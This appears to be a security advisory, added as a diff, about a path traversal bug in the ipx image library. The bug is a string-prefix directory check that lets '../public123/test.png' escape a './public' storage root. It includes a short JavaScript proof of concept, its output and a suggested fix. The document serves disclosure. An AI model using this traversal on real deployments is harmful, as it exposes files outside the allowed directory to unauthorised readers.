@@ -1,0 +1,58 @@
+IPX Allows Path Traversal via Prefix Matching Bypass
+
+### Summary
+
+The approach used to check whether a path is within allowed directories is vulnerable to path prefix bypass when the allowed directories do not end with a path separator. This occurs because the check relies on a raw string prefix comparison.
+
+
+### PoC
+
+- setup
+```
+mkdir ~/public123
+move a png file under ~/public123 with name test.png
+cd
+npm i ipx 
+```
+
+- `main.js`
+```js
+import { createIPX, ipxFSStorage } from "ipx";
+
+const ipx = createIPX({
+  storage: ipxFSStorage({ dir: "./public" }),
+});
+
+
+(async () => { 
+    {
+        const source = await ipx("../public123/test.png"); // access file outside ./public dir because of same prefix folder
+        const { data, format } = await source.process();
+        console.log(format) // print image data
+    }
+    {
+        try {
+            const source = await ipx("../publi123/test.png"); // forbidden path: the prefix is not the same
+            const { data, format } = await source.process();
+            console.log(data)
+        } catch (err) {
+            console.log(err.message) // Forbidden path:
+        }
+
+    }
+
+})()
+```
+
+- `node main.js`
+```
+png
+Forbidden path: /../publi123/test.png
+```
+
+### Impact
+Path Traversal
+
+### Possible Fix
+
+Check if the `dir` ends with `/` (path separator) and if not, add before calling `startsWith`
